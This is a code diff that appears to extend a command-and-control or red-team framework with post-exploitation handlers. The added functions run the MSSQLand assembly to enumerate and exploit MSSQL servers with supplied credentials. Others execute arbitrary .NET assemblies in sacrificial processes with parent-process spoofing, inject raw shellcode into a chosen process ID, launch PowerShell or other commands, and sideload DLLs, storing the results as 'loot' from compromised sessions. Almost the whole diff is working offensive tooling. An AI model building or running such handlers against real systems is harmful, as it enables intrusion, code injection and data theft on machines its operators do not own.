@@ -11,7 +11,9 @@ from pathlib import Path
 from .base import (
     BaseOperation, save_loot_file, extract_download_data,
     execute_assembly_sacrificial, execute_assembly_inprocess,
-    execute_long, parse_process_params, parse_execute_params, resolve_ppid,
+    execute_long, sideload_with_params,
+    parse_process_params, parse_execute_params,
+    parse_shellcode_params, resolve_shellcode_pid, resolve_ppid,
 )
 
 
@@ -1008,3 +1010,345 @@ async def run_impersonate(op_id: str, session_id: str, params: dict):
         op.log(f"Successfully impersonated {username}")
     except Exception as e:
         op.log(f"Impersonate failed: {e}", level="error")
+
+
+async def run_mssqland(op_id: str, session_id: str, params: dict):
+    """Execute MSSQLand .NET assembly for MSSQL enumeration and exploitation.
+
+    Builds the MSSQLand CLI:
+        /h:<target> /c:<auth> [/u:<user> /p:<pass> /d:<domain>] [/l:"<links>"] /a:<action> ["<action_args>"]
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+    target = params.get("target", "").strip()
+    auth_method = params.get("auth_method", "token").strip()
+    auth_user = params.get("auth_user", "").strip()
+    auth_password = params.get("auth_password", "").strip()
+    auth_domain = params.get("auth_domain", "").strip()
+    links = params.get("links", "").strip()
+    action = params.get("mssql_action", "whoami").strip()
+    action_args = params.get("action_args", "").strip()
+
+    if not filepath:
+        op.log("No MSSQLand binary path provided", level="error")
+        return
+
+    if not target:
+        op.log("No target hostname provided", level="error")
+        return
+
+    assembly_path = Path(filepath)
+    if not assembly_path.exists():
+        op.log(f"MSSQLand binary not found: {assembly_path}", level="error")
+        return
+
+    assembly_data = assembly_path.read_bytes()
+    op.log(f"Loaded MSSQLand: {assembly_path.name} ({len(assembly_data)} bytes)")
+
+    # Check quiet flag
+    def _is_checked(val):
+        if isinstance(val, str):
+            return val.lower() not in ("false", "0", "off", "")
+        return bool(val)
+
+    quiet = _is_checked(params.get("quiet", True))
+
+    # Build MSSQLand argument string
+    parts = [f"/h:{target}", f"/c:{auth_method}"]
+
+    if auth_method in ("local", "entraid", "azure"):
+        if auth_user:
+            parts.append(f"/u:{auth_user}")
+        if auth_password:
+            parts.append(f"/p:{auth_password}")
+    elif auth_method == "domain":
+        if auth_user:
+            parts.append(f"/u:{auth_user}")
+        if auth_password:
+            parts.append(f"/p:{auth_password}")
+        if auth_domain:
+            parts.append(f"/d:{auth_domain}")
+
+    if quiet:
+        parts.append("/s")
+
+    if links:
+        parts.append(f'/l:"{links}"')
+
+    if action == "other":
+        other_action = params.get("other_action", "").strip()
+        if not other_action:
+            op.log("No custom action provided", level="error")
+            return
+        parts.append(f"/a:{other_action}")
+    else:
+        parts.append(f"/a:{action}")
+        if action_args:
+            parts.append(f'"{action_args}"')
+
+    arguments = " ".join(parts)
+
+    proc_cfg = parse_process_params(params)
+    ppid = await resolve_ppid(session, proc_cfg["ppid"])
+    proc_args_str = " ".join(proc_cfg["process_args"])
+    op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+
+    op.log(f"[*] execute-assembly -- MSSQLand {arguments}")
+
+    try:
+        result = await execute_assembly_sacrificial(
+            session,
+            assembly_data,
+            arguments=arguments,
+            timeout=600,
+            process=proc_cfg["process"],
+            ppid=ppid,
+            process_args=proc_cfg["process_args"],
+        )
+
+        if result.Response and result.Response.Err:
+            op.log(f"MSSQLand error: {result.Response.Err}", level="error")
+            return
+
+        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        if output.strip():
+            local = save_loot_file(op.op_id, op.session_id, "mssqland_output.txt", output.encode())
+            op.store_loot(
+                "enumeration",
+                f"MSSQLand {action} — {target}",
+                file_path=local,
+                description=f"MSSQLand /h:{target} /a:{action}",
+                size_bytes=len(output),
+            )
+            op.log(f"MSSQLand results collected ({len(output)} bytes)")
+        else:
+            op.log("MSSQLand executed (no output)")
+    except Exception as e:
+        op.log(f"MSSQLand failed: {e}", level="error")
+
+
+async def run_generic_assembly(op_id: str, session_id: str, params: dict):
+    """Execute a .NET assembly from a local file path.
+
+    Parameters (from action template):
+        filepath: Local path to the .NET assembly
+        arguments: Arguments to pass to the assembly
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+    arguments = params.get("arguments", "").strip()
+
+    if not filepath:
+        op.log("No assembly path provided", level="error")
+        return
+
+    assembly_path = Path(filepath)
+    if not assembly_path.exists():
+        op.log(f"Assembly not found: {assembly_path}", level="error")
+        return
+
+    assembly_data = assembly_path.read_bytes()
+    op.log(f"Loaded assembly: {assembly_path.name} ({len(assembly_data)} bytes)")
+
+    proc_cfg = parse_process_params(params)
+    ppid = await resolve_ppid(session, proc_cfg["ppid"])
+    proc_args_str = " ".join(proc_cfg["process_args"])
+    op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+
+    op.log(f"[*] execute-assembly -- {assembly_path.name} {arguments}")
+
+    try:
+        result = await execute_assembly_sacrificial(
+            session,
+            assembly_data,
+            arguments=arguments,
+            timeout=600,
+            process=proc_cfg["process"],
+            ppid=ppid,
+            process_args=proc_cfg["process_args"],
+        )
+
+        if result.Response and result.Response.Err:
+            op.log(f"execute-assembly error: {result.Response.Err}", level="error")
+            return
+
+        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        if output.strip():
+            local = save_loot_file(op.op_id, op.session_id, "assembly_output.txt", output.encode())
+            op.store_loot(
+                "execution",
+                f"{assembly_path.name} Output",
+                file_path=local,
+                description=f"execute-assembly {assembly_path.name} {arguments}",
+                size_bytes=len(output),
+            )
+            op.log(f"Output collected ({len(output)} bytes)")
+        else:
+            op.log("Assembly executed (no output)")
+    except Exception as e:
+        op.log(f"execute-assembly failed: {e}", level="error")
+
+
+async def run_generic_shellcode(op_id: str, session_id: str, params: dict):
+    """Execute raw shellcode via execute-shellcode.
+
+    Parameters (from action template):
+        filepath: Local path to the shellcode binary
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+
+    if not filepath:
+        op.log("No shellcode path provided", level="error")
+        return
+
+    sc_path = Path(filepath)
+    if not sc_path.exists():
+        op.log(f"Shellcode file not found: {sc_path}", level="error")
+        return
+
+    shellcode_data = sc_path.read_bytes()
+    op.log(f"Loaded shellcode: {sc_path.name} ({len(shellcode_data)} bytes)")
+
+    sc_cfg = parse_shellcode_params(params)
+    shellcode_pid = await resolve_shellcode_pid(session, sc_cfg["shellcode_pid"])
+    op.log(f"Injection target: PID {shellcode_pid or 'self'}")
+
+    op.log(f"[*] execute-shellcode -p {shellcode_pid} -- {sc_path.name}")
+
+    try:
+        await session.execute_shellcode(data=shellcode_data, rwx=False, pid=shellcode_pid)
+        op.log("Shellcode executed (fire-and-forget, output not captured)")
+    except Exception as e:
+        op.log(f"execute-shellcode failed: {e}", level="error")
+
+
+async def run_generic_execute(op_id: str, session_id: str, params: dict):
+    """Execute a process with arguments using the execute method.
+
+    Parameters (from action template):
+        process: Process to execute (default: powershell.exe)
+        arguments: Arguments string
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    process = params.get("process", "powershell.exe").strip()
+    arguments = params.get("arguments", "").strip()
+
+    if not process:
+        op.log("No process specified", level="error")
+        return
+
+    exec_cfg = parse_execute_params(params)
+    ppid = await resolve_ppid(session, exec_cfg["ppid"])
+    op.log(f"Execute config: PPID {exec_cfg['ppid']} -> {ppid or 'none'}")
+
+    args = arguments.split() if arguments else []
+    op.log(f"[*] execute -- {process} {arguments}")
+
+    try:
+        result = await execute_long(
+            session,
+            process,
+            args,
+            output=True,
+            timeout=600,
+            ppid=ppid,
+        )
+
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+
+        if stderr.strip():
+            op.log(f"stderr: {stderr[:500]}", level="warn")
+
+        if stdout.strip():
+            safe_name = process.replace("\\", "_").replace(".exe", "") + "_output.txt"
+            local = save_loot_file(op.op_id, op.session_id, safe_name, stdout.encode())
+            op.store_loot(
+                "execution",
+                f"{process} Output",
+                file_path=local,
+                description=f"execute {process} {arguments}",
+                size_bytes=len(stdout),
+            )
+            op.log(f"Output collected ({len(stdout)} bytes)")
+        else:
+            op.log("Executed (no stdout)")
+    except Exception as e:
+        op.log(f"execute failed: {e}", level="error")
+
+
+async def run_generic_sideload(op_id: str, session_id: str, params: dict):
+    """Sideload a shared library (DLL) in a sacrificial process.
+
+    Parameters (from action template):
+        filepath: Local path to the DLL
+        arguments: Arguments to pass
+        entry_point: DLL entry point function name
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+    arguments = params.get("arguments", "").strip()
+    entry_point = params.get("entry_point", "").strip()
+
+    if not filepath:
+        op.log("No DLL path provided", level="error")
+        return
+
+    dll_path = Path(filepath)
+    if not dll_path.exists():
+        op.log(f"DLL not found: {dll_path}", level="error")
+        return
+
+    dll_data = dll_path.read_bytes()
+    op.log(f"Loaded DLL: {dll_path.name} ({len(dll_data)} bytes)")
+
+    proc_cfg = parse_process_params(params)
+    ppid = await resolve_ppid(session, proc_cfg["ppid"])
+    proc_args_str = " ".join(proc_cfg["process_args"])
+    op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+
+    ep_display = f" (entry: {entry_point})" if entry_point else ""
+    op.log(f"[*] sideload -- {dll_path.name} {arguments}{ep_display}")
+
+    try:
+        result = await sideload_with_params(
+            session,
+            data=dll_data,
+            process_name=proc_cfg["process"],
+            arguments=arguments,
+            entry_point=entry_point,
+            ppid=ppid,
+            process_args=proc_cfg["process_args"],
+            timeout=600,
+        )
+
+        if result.Response and result.Response.Err:
+            op.log(f"sideload error: {result.Response.Err}", level="error")
+            return
+
+        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        if output.strip():
+            local = save_loot_file(op.op_id, op.session_id, "sideload_output.txt", output.encode())
+            op.store_loot(
+                "execution",
+                f"{dll_path.name} Output",
+                file_path=local,
+                description=f"sideload {dll_path.name} {arguments}",
+                size_bytes=len(output),
+            )
+            op.log(f"Output collected ({len(output)} bytes)")
+        else:
+            op.log("Sideload executed (no output)")
+    except Exception as e:
+        op.log(f"sideload failed: {e}", level="error")
